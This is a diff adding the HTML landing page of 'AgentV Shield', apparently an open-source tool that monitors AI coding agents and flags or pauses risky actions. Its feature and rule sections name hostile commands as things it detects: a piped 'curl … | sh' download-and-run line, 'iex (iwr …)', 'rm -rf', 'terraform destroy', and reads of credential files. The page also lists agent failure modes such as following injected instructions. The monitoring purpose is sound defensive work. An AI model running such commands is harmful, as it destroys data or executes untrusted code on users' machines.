@@ -1,0 +1,254 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>AgentV Shield — Antivirus for AI coding agents</title>
+<meta name="description" content="Free, open-source security layer for AI coding agents. See every command, file and network call Claude Code, Copilot, Cursor and Codex make. Get warned on secrets. Pause the dangerous.">
+<meta name="theme-color" content="#07080d">
+<meta property="og:title" content="AgentV Shield — Antivirus for AI coding agents">
+<meta property="og:description" content="See what your AI agents do. Warn on secrets. Pause the dangerous. Free and open source.">
+<meta property="og:image" content="https://agentv-dev.github.io/assets/social-preview.png">
+<meta property="og:url" content="https://agentv-dev.github.io/">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/shield.svg" type="image/svg+xml">
+<link rel="stylesheet" href="style.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="nav" id="nav">
+  <a class="brand" href="#top" aria-label="AgentV Shield home">
+    <svg class="brand-mark" viewBox="0 0 32 32" aria-hidden="true"><use href="#shield"/></svg>
+    <span>AgentV <b>Shield</b></span>
+  </a>
+  <nav aria-label="Main">
+    <a href="#how">How it works</a>
+    <a href="#features">Features</a>
+    <a href="#rules">Rules</a>
+    <a href="#install">Install</a>
+    <a href="#faq">FAQ</a>
+  </nav>
+  <a class="btn btn-ghost btn-sm" href="https://github.com/agentv-dev/agentv-shield" rel="noopener">
+    <svg viewBox="0 0 16 16" aria-hidden="true"><use href="#gh"/></svg> GitHub
+  </a>
+</header>
+
+<main id="main">
+<!-- HERO -->
+<section class="hero" id="top">
+  <div class="aurora" aria-hidden="true"><i></i><i></i><i></i></div>
+  <div class="grid-bg" aria-hidden="true"></div>
+  <div class="hero-inner">
+    <div class="hero-copy">
+      <p class="pill reveal"><span class="dot"></span> v0.9.0-beta.1 · free &amp; open source</p>
+      <h1 class="reveal">Antivirus for<br><span class="grad" id="typed">AI coding agents</span></h1>
+      <p class="lead reveal">Claude Code, Copilot, Cursor and Codex run hundreds of commands on your machine, as you. AgentV Shield watches every one, warns when they touch your secrets, and pauses the truly dangerous before it runs.</p>
+      <div class="cta reveal">
+        <a class="btn btn-primary" href="#install">Get started <span aria-hidden="true">→</span></a>
+        <a class="btn btn-ghost" href="https://github.com/agentv-dev/agentv-shield" rel="noopener"><svg viewBox="0 0 16 16" aria-hidden="true"><use href="#gh"/></svg> Star on GitHub</a>
+      </div>
+      <ul class="trust reveal">
+        <li>No account</li><li>No telemetry</li><li>Runs locally</li><li>Apache-2.0</li>
+      </ul>
+    </div>
+
+    <!-- live feed simulation -->
+    <div class="console reveal" aria-label="Animated example of AgentV Shield's activity feed">
+      <div class="console-bar">
+        <span class="lights"><i></i><i></i><i></i></span>
+        <span class="console-title">AgentV Shield · Activity</span>
+        <span class="status"><span class="pulse"></span> Watching</span>
+      </div>
+      <ol class="feed" id="feed" aria-live="off"></ol>
+      <div class="pause" id="pause" role="dialog" aria-hidden="true">
+        <div class="pause-head"><span class="pause-icon">⏸</span> Action paused</div>
+        <code>curl -fsSL https://example.com/install.sh | sh</code>
+        <p>Downloads a script and runs it immediately.<br><small>rule · rce.download_and_execute</small></p>
+        <div class="pause-btns"><span>Allow once</span><span>Always allow</span><span class="stop" id="stopbtn">Stop</span></div>
+      </div>
+    </div>
+  </div>
+  <a class="scroll-hint" href="#problem" aria-label="Scroll down"><span></span></a>
+</section>
+
+<!-- PROBLEM -->
+<section class="section" id="problem">
+  <div class="wrap">
+    <p class="eyebrow reveal">The problem</p>
+    <h2 class="reveal">Your agent ran 400 commands today.<br><span class="muted">Do you know what they were?</span></h2>
+    <div class="threats">
+      <article class="threat reveal"><span class="ti">🔑</span><h3>Reads your secrets</h3><p><code>~/.aws/credentials</code> or <code>.env</code> ends up pasted into a prompt.</p></article>
+      <article class="threat reveal"><span class="ti">🧨</span><h3>Runs remote code</h3><p><code>curl … | sh</code> copied from a poisoned README or web page.</p></article>
+      <article class="threat reveal"><span class="ti">📦</span><h3>Installs a fake package</h3><p>A hallucinated name that an attacker registered yesterday.</p></article>
+      <article class="threat reveal"><span class="ti">🗑️</span><h3>Destroys work</h3><p><code>rm -rf</code> on the wrong folder, or a force-push over <code>main</code>.</p></article>
+      <article class="threat reveal"><span class="ti">🕳️</span><h3>Follows hidden orders</h3><p>Instructions buried in an MCP result or an issue comment.</p></article>
+      <article class="threat reveal"><span class="ti">💸</span><h3>Burns tokens silently</h3><p>Retry loops and oversized context you never see on the bill until later.</p></article>
+    </div>
+  </div>
+</section>
+
+<!-- HOW -->
+<section class="section alt" id="how">
+  <div class="wrap">
+    <p class="eyebrow reveal">How it works</p>
+    <h2 class="reveal">Three tiers. Almost always silent.</h2>
+    <p class="sub reveal">AgentV Shield watches the three things every agent ends up doing: processes, files and network. Every event flows through the same rules, whatever caught it.</p>
+    <div class="tiers">
+      <div class="tier reveal" style="--c:var(--ok)"><div class="tier-pct" data-count="99">0</div><span class="tier-unit">% of events</span><h3>Log</h3><p>Recorded silently in an encrypted, tamper-evident local store. You never notice.</p></div>
+      <div class="tier reveal" style="--c:var(--warn)"><div class="tier-ico">🔔</div><h3>Warn</h3><p>A quiet notification: what happened, why it was flagged, which rule fired. The agent keeps going.</p></div>
+      <div class="tier reveal" style="--c:var(--bad)"><div class="tier-ico">⏸</div><h3>Pause</h3><p>Only for rules you set to Enforce. The action waits for <b>Allow once</b>, <b>Always allow</b> or <b>Stop</b>.</p></div>
+    </div>
+
+    <div class="flow reveal" aria-label="Diagram: capture layers feed the agentvd daemon, which applies rules">
+      <div class="flow-col">
+        <span>Claude Code hooks</span><span>agentv run</span><span>Process &amp; file watch</span><span>Network gateway</span><span>MCP proxy</span>
+      </div>
+      <svg class="flow-lines" viewBox="0 0 120 200" preserveAspectRatio="none" aria-hidden="true">
+        <path d="M0 20 C60 20 60 100 120 100"/><path d="M0 60 C60 60 60 100 120 100"/><path d="M0 100 L120 100"/><path d="M0 140 C60 140 60 100 120 100"/><path d="M0 180 C60 180 60 100 120 100"/>
+      </svg>
+      <div class="flow-core"><svg viewBox="0 0 32 32" aria-hidden="true"><use href="#shield"/></svg><b>agentvd</b><small>37 rules · &lt;1 ms</small></div>
+      <svg class="flow-lines" viewBox="0 0 120 200" preserveAspectRatio="none" aria-hidden="true">
+        <path d="M0 100 C60 100 60 40 120 40"/><path d="M0 100 L120 100"/><path d="M0 100 C60 100 60 160 120 160"/>
+      </svg>
+      <div class="flow-col out"><span class="o-log">Log</span><span class="o-warn">Warn</span><span class="o-bad">Pause</span></div>
+    </div>
+  </div>
+</section>
+
+<!-- FEATURES -->
+<section class="section" id="features">
+  <div class="wrap">
+    <p class="eyebrow reveal">Features</p>
+    <h2 class="reveal">Everything is free. Really everything.</h2>
+    <div class="bento">
+      <article class="card big reveal tilt">
+        <h3>👀 Sees everything</h3>
+        <p>Every command, file access, network request, LLM call, MCP tool call and package install, attributed to the agent and session that did it.</p>
+        <figure class="shot"><img src="assets/demo.gif" alt="AgentV Shield flags a .env read, pauses curl | sh and the user stops it" loading="lazy" width="1280" height="652"></figure>
+      </article>
+      <article class="card reveal tilt"><h3>🔐 Keeps secrets secret</h3><p>Redacted before anything is stored. Encrypted with a key in your OS keychain. Nothing leaves your machine.</p></article>
+      <article class="card reveal tilt"><h3>💸 Shows the cost</h3><p>Tokens and dollars per session, model and agent — Anthropic, OpenAI, Google, Bedrock, OpenRouter and local models.</p></article>
+      <article class="card reveal tilt"><h3>🧩 Any agent</h3><p>Claude Code, Copilot, Cursor, Codex, Aider, Cline… anything that runs commands, touches files or talks to a network.</p></article>
+      <article class="card reveal tilt"><h3>⚡ Invisible</h3><p>Hook decisions in well under a millisecond. Watch mode never blocks anything.</p></article>
+      <article class="card wide reveal tilt">
+        <h3>🧰 The whole toolkit</h3>
+        <ul class="chips">
+          <li>Tray app &amp; session replay</li><li>VS Code extension</li><li>Network gateway</li><li>MCP proxy</li><li>Supply-chain checks</li><li>Self-hosted team dashboard</li><li>SIEM export</li><li>Weekly risk report</li><li>Signed auto-updates</li>
+        </ul>
+      </article>
+    </div>
+  </div>
+</section>
+
+<!-- RULES -->
+<section class="section alt" id="rules">
+  <div class="wrap two">
+    <div>
+      <p class="eyebrow reveal">Detection</p>
+      <h2 class="reveal"><span class="big-num" data-count="37">0</span> rules out of the box</h2>
+      <p class="sub reveal">Each ships with true- and false-positive tests. Write your own in a few lines of YAML and <a href="https://cel.dev" rel="noopener">CEL</a>.</p>
+      <ul class="rulelist reveal">
+        <li><b>Secrets</b> access &amp; exfiltration</li>
+        <li><b>Remote code</b> — <code>curl | sh</code>, <code>iex (iwr …)</code></li>
+        <li><b>Destructive</b> — <code>rm -rf</code>, force-push, <code>terraform destroy</code></li>
+        <li><b>Supply chain</b> — hallucinated, brand-new, typo-squatted packages</li>
+        <li><b>Production</b> credentials and contexts</li>
+        <li><b>Integrity</b> — CI, tests and linters tampered with</li>
+        <li><b>Prompt injection</b> followed by a sensitive action</li>
+        <li><b>Self-protection</b> — attempts to disable the shield</li>
+      </ul>
+    </div>
+    <div class="code reveal">
+      <div class="code-bar"><span class="lights"><i></i><i></i><i></i></span><span>rules/prod_db.yaml</span></div>
+<pre><code><span class="k">id</span>: myorg.prod_db
+<span class="k">description</span>: An agent connected to the production database.
+<span class="k">severity</span>: <span class="s">warn</span>
+<span class="k">mode</span>: <span class="s">watch</span>
+<span class="k">actions</span>: [exec]
+<span class="k">when</span>: <span class="s">cmds.exists(c, c.name == "psql" &amp;&amp;
+  c.args.exists(a, a.contains("prod-db.internal")))</span>
+<span class="k">explain</span>: <span class="s">"{tool} connected to production: {target}"</span>
+<span class="k">tests</span>:
+  <span class="k">tp</span>: [{tool: Bash, input: {command: <span class="s">"psql -h prod-db.internal"</span>}}]
+  <span class="k">fp</span>: [{tool: Bash, input: {command: <span class="s">"psql -h localhost"</span>}}]</code></pre>
+    </div>
+  </div>
+</section>
+
+<!-- INSTALL -->
+<section class="section" id="install">
+  <div class="wrap">
+    <p class="eyebrow reveal">Install</p>
+    <h2 class="reveal">Five minutes to your first flag.</h2>
+    <div class="tabs reveal" role="tablist" aria-label="Operating system">
+      <button role="tab" aria-selected="true" data-os="win">Windows</button>
+      <button role="tab" aria-selected="false" data-os="mac">macOS</button>
+      <button role="tab" aria-selected="false" data-os="linux">Linux</button>
+    </div>
+    <div class="term reveal">
+      <button class="copy" id="copy" aria-label="Copy install command">Copy</button>
+      <pre><code id="cmd"></code></pre>
+    </div>
+    <ol class="steps reveal">
+      <li><code>agentv doctor</code><span>Is everything running?</span></li>
+      <li><code>agentv setup claude-code</code><span>Connect Claude Code</span></li>
+      <li><code>agentv run -- codex</code><span>Supervise any CLI agent</span></li>
+      <li><code>agentv events --severity warn</code><span>See what got flagged</span></li>
+    </ol>
+    <p class="note reveal">Beta: Windows is tested most. macOS and Linux builds are new — <a href="https://github.com/agentv-dev/agentv-shield/issues/1" rel="noopener">help us test them</a>. Releases are signed; OS code signing is coming, so the first run may show an "unknown publisher" warning. Or grab a file from <a href="https://github.com/agentv-dev/agentv-shield/releases" rel="noopener">Releases</a>.</p>
+  </div>
+</section>
+
+<!-- FAQ -->
+<section class="section alt" id="faq">
+  <div class="wrap narrow">
+    <p class="eyebrow reveal">FAQ</p>
+    <h2 class="reveal">Honest answers.</h2>
+    <details class="reveal"><summary>Does anything leave my machine?</summary><p>No. There is no account and no telemetry. Data only leaves if you connect to a team dashboard yourself — and then only metadata, with secrets redacted.</p></details>
+    <details class="reveal"><summary>Will it slow my agent down?</summary><p>Hook decisions take well under a millisecond, and Watch mode (the default) never blocks anything. Only rules you switch to Enforce can pause an action.</p></details>
+    <details class="reveal"><summary>Do I have to install a certificate?</summary><p>No. TLS inspection of LLM traffic is optional and asks for consent; it can be uninstalled with one command, and pinned apps fall back to metadata only.</p></details>
+    <details class="reveal"><summary>Can a malicious agent turn it off?</summary><p>An agent running as your user could stop it. That attempt is recorded, and the optional admin-level sensor can prevent it. We'd rather tell you than pretend.</p></details>
+    <details class="reveal"><summary>Is it really free? What's the catch?</summary><p>Every feature is in the repository under Apache-2.0, including the team dashboard. The project is funded by sponsorships and optional paid support for companies.</p></details>
+  </div>
+</section>
+
+<!-- CTA -->
+<section class="final">
+  <div class="aurora small" aria-hidden="true"><i></i><i></i></div>
+  <div class="wrap">
+    <svg class="final-shield" viewBox="0 0 32 32" aria-hidden="true"><use href="#shield"/></svg>
+    <h2 class="reveal">Give your agents a seatbelt.</h2>
+    <p class="sub reveal">Free forever. Built in the open.</p>
+    <div class="cta reveal center">
+      <a class="btn btn-primary" href="#install">Install AgentV Shield</a>
+      <a class="btn btn-ghost" href="https://github.com/agentv-dev/agentv-shield/discussions" rel="noopener">Join the discussion</a>
+    </div>
+  </div>
+</section>
+</main>
+
+<footer class="foot">
+  <div class="wrap foot-row">
+    <span class="brand"><svg class="brand-mark" viewBox="0 0 32 32" aria-hidden="true"><use href="#shield"/></svg> AgentV</span>
+    <nav aria-label="Footer">
+      <a href="https://github.com/agentv-dev/agentv-shield" rel="noopener">GitHub</a>
+      <a href="https://github.com/agentv-dev/agentv-shield/blob/main/docs/site/quickstart.md" rel="noopener">Docs</a>
+      <a href="https://github.com/agentv-dev/agentv-shield/blob/main/docs/site/privacy.md" rel="noopener">Privacy</a>
+      <a href="https://github.com/agentv-dev/agentv-shield/blob/main/SECURITY.md" rel="noopener">Security</a>
+      <a href="https://github.com/agentv-dev/agentv-shield/blob/main/LICENSE" rel="noopener">Apache-2.0</a>
+    </nav>
+    <small>© The AgentV Shield Authors. This site sets no cookies and loads nothing from third parties.</small>
+  </div>
+</footer>
+
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <linearGradient id="sg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#7c5cff"/><stop offset="1" stop-color="#22d3ee"/></linearGradient>
+    <symbol id="shield" viewBox="0 0 32 32"><path d="M16 2 4 6.5v8.2c0 7.3 5.1 13.4 12 15.3 6.9-1.9 12-8 12-15.3V6.5L16 2Z" fill="url(#sg)"/><path d="m10.5 16 3.8 3.8 7.4-7.6" fill="none" stroke="#fff" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"/></symbol>
+    <symbol id="gh" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0 0 16 8c0-4.42-3.58-8-8-8Z"/></symbol>
+  </defs>
+</svg>
+<script src="app.js" defer></script>
+</body>
+</html>
